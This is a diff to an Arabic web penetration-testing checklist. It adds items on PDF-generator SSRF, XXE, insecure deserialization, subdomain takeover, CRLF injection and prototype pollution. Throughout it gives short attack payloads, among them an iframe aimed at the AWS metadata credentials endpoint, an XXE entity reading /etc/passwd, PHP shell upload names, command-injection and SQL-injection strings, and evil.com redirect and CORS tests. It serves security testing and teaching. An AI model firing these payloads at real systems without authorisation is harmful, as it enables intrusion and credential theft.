@@ -53,21 +53,34 @@
   - AWS: `http://169.254.169.254/latest/meta-data/iam/security-credentials/`
   - GCP: `http://metadata.google.internal/computeMetadata/v1/`
   - بدائل Localhost: `http://127.1/`, `http://0.0.0.0/`, `http://2130706433/`
+- [ ] **Headless Chrome & PDF SSRF**: إذا كان الموقع يحول HTML إلى PDF (فواتير، بروفايل، تقارير)، احقن `<iframe>` أو `<img>` أو XHR لقراءة الملفات وميتاداتا السحابة:
+  ```html
+  <iframe src="http://169.254.169.254/latest/meta-data/iam/security-credentials/" width="800" height="400"></iframe>
+  ```
+  ➡️ [[07-server-side-vulnerabilities/01-ssrf/pdf-generators-headless-chrome-ssrf|📖 دليل Headless Chrome SSRF]]
 - [ ] **Blind SSRF**: ضع نطاق من Burp Collaborator وراقب اتصالات DNS/HTTP.
 - [ ] **Open Redirect**: جرب `//evil.com`, `https://target.com@evil.com`.
 
 ---
 
-## 5. فحص نماذج رفع الملفات (File Uploads) ➡️ [[07-server-side-vulnerabilities/03-file-upload-and-traversal/extension-and-mime-bypasses|📖 دليل تجاوز فلاتر رفع الملفات]]
+## 5. فحص نماذج رفع الملفات ومعالجة البيانات (File Uploads & XML) ➡️ [[07-server-side-vulnerabilities/03-file-upload-and-traversal/extension-and-mime-bypasses|📖 دليل تجاوز فلاتر رفع الملفات]] | [[07-server-side-vulnerabilities/05-xxe-injection/xxe-injection|📖 دليل XXE Injection]]
 
 - [ ] **رفع شل مباشر**: سمِّ الملف `shell.php` أو `shell.phtml` مع تغيير `Content-Type: image/jpeg`.
 - [ ] **الامتدادات المزدوجة والتخطي**: `shell.php.jpg`, `shell.php%00.jpg`, `shell.pHp`.
 - [ ] **تخطي المسار في اسم الملف**: سمِّ الملف `../../../../var/www/html/shell.php`.
-- [ ] **حقن SVG XSS**: ارفع ملف `.svg` يحتوي على `<script>alert(1)</script>`.
+- [ ] **حقن SVG XSS / XXE**: ارفع ملف `.svg` يحتوي على `<script>alert(1)</script>` أو Entity لقراءة الملفات.
+- [ ] **حقن XXE في طلبات XML أو ملفات Office**:
+  - استبدل محتوى JSON بـ XML وأرسل:
+    ```xml
+    <?xml version="1.0" encoding="UTF-8"?>
+    <!DOCTYPE foo [ <!ENTITY xxe SYSTEM "file:///etc/passwd"> ]>
+    <user><name>&xxe;</name></user>
+    ```
+  - فك ضغط ملف Excel (`.xlsx`)، احقن Entity داخل `xl/workbook.xml`، ثم أعد الضغط وارفعه. ➡️ [[07-server-side-vulnerabilities/05-xxe-injection/xxe-injection|📖 دليل XXE Injection]]
 
 ---
 
-## 6. فحص نصوص الإدخال وحقول البحث (Input Reflection) ➡️ [[08-client-side-vulnerabilities/01-xss/reflected-xss-methodology|📖 دليل XSS]] | [[07-server-side-vulnerabilities/02-sql-and-nosql-injection/union-and-error-based-sqli|📖 دليل SQL Injection]]
+## 6. فحص نصوص الإدخال والبيانات المسلسلة (Input Reflection & Deserialization) ➡️ [[08-client-side-vulnerabilities/01-xss/reflected-xss-methodology|📖 دليل XSS]] | [[07-server-side-vulnerabilities/02-sql-and-nosql-injection/union-and-error-based-sqli|📖 دليل SQL Injection]] | [[07-server-side-vulnerabilities/04-command-injection-and-ssti/insecure-deserialization|📖 دليل Deserialization]]
 
 - [ ] **فحص الرموز الخاصة**: احقن `'"<>&;` وافحص أي الرموز مرت في الكود المصدري بدون تحويل.
 - [ ] **حمولات XSS السريعة**:
@@ -77,11 +90,37 @@
 - [ ] **حقن SSTI**: احقن `{{7*7}}` أو `${7*7}`. إذا ظهرت `49` فالسيرفر مصاب بحقن قوالب!
 - [ ] **حقن أوامر النظام**: احقن `; id` أو `| id` أو `$(id)`.
 - [ ] **حقن SQLi**: احقن `'` أو `"` لمشاهدة خطأ السيرفر، أو `' OR sleep(10)-- -` لفحص التأخير الزمني.
+- [ ] **إلغاء التسلسل غير الآمن (Insecure Deserialization)**:
+  - Java: ابحث عن `rO0AB...` (Base64 لـ `AC ED 00 05`) واستخدم `ysoserial`.
+  - PHP: ابحث عن `O:4:"User":...` في الكوكيز أو التوكنات.
+  - Python: ابحث عن كائنات Pickle المشفرة بـ Base64. ➡️ [[07-server-side-vulnerabilities/04-command-injection-and-ssti/insecure-deserialization|📖 دليل Deserialization]]
 
 ---
 
-## 7. فحص الترويسات وإعدادات البروكسي (Headers & Edge) ➡️ [[02-edge-and-infrastructure/01-reverse-proxy-hop-by-hop-headers|📖 دليل Hop-by-Hop]] | [[02-edge-and-infrastructure/02-web-cache-poisoning|📖 دليل تسميم الكاش]]
+## 7. فحص الترويسات وإعدادات البروكسي والنطاقات (Headers, Edge & Subdomains) ➡️ [[02-edge-and-infrastructure/01-reverse-proxy-hop-by-hop-headers|📖 دليل Hop-by-Hop]] | [[02-edge-and-infrastructure/05-subdomain-takeover|📖 دليل Subdomain Takeover]]
 
 - [ ] **Hop-by-Hop Header**: أضف `Connection: close, X-Forwarded-For` للالتفاف على فلاتر WAF.
 - [ ] **CORS Misconfiguration**: أضف `Origin: https://evil.com` أو `Origin: null`. هل تعود الاستجابة بـ `Access-Control-Allow-Credentials: true`؟
 - [ ] **Web Cache Deception**: أضف `/test.css` إلى نهاية مسار إعدادات الحساب الشخصي. هل يظهر رد `200 OK` مع كاش عام لبياناتك؟
+- [ ] **الاستيلاء على النطاقات الفرعية (Subdomain Takeover)**:
+  - افحص سجلات CNAME المعلقة التي تشير إلى خدمات ملغاة (S3, GitHub Pages, Heroku, Azure):
+    ```bash
+    subzy run --targets domains.txt --hide_fails
+    ```
+  - ➡️ [[02-edge-and-infrastructure/05-subdomain-takeover|📖 دليل Subdomain Takeover]]
+- [ ] **حقن CRLF وتسميم الاستجابة (CRLF Injection)**:
+  - احقن `%0d%0aSet-Cookie: admin=1` أو `%0d%0aContent-Type: text/html%0d%0a%0d%0a<script>alert(1)</script>` في معاملات إعادة التوجيه.
+  - ➡️ [[02-edge-and-infrastructure/06-crlf-injection|📖 دليل CRLF Injection]]
+
+---
+
+## 8. فحص واجهات البرمجة والويب الحديث (APIs & Modern Web) ➡️ [[06-api-and-modern-web/04-prototype-pollution/prototype-pollution|📖 دليل Prototype Pollution]] | [[06-api-and-modern-web/01-rest-api/mass-assignment-json-injection|📖 دليل Mass Assignment]]
+
+- [ ] **Prototype Pollution (Client-side & Server-side)**:
+  - في معاملات JSON: `{"__proto__": {"admin": true, "polluted": "yes"}}`
+  - في معاملات URL: `?__proto__[polluted]=true` أو `?constructor[prototype][polluted]=true`
+  - افحص في Console المتصفح: `Object.prototype.polluted`.
+  - في NodeJS Express/EJS: اختبر الوصول لـ RCE بتلويث `outputFunctionName`.
+  - ➡️ [[06-api-and-modern-web/04-prototype-pollution/prototype-pollution|📖 دليل Prototype Pollution]]
+- [ ] **GraphQL Introspection**: أرسل `{"query": "{__schema{types{name}}}"}` لاستخراج جميع الأنواع والروابط المخفية.
+- [ ] **WebSockets CSWSH**: افحص مصادقة WebSocket handshake بدون ترويسة Origin أو حماية CSRF token.
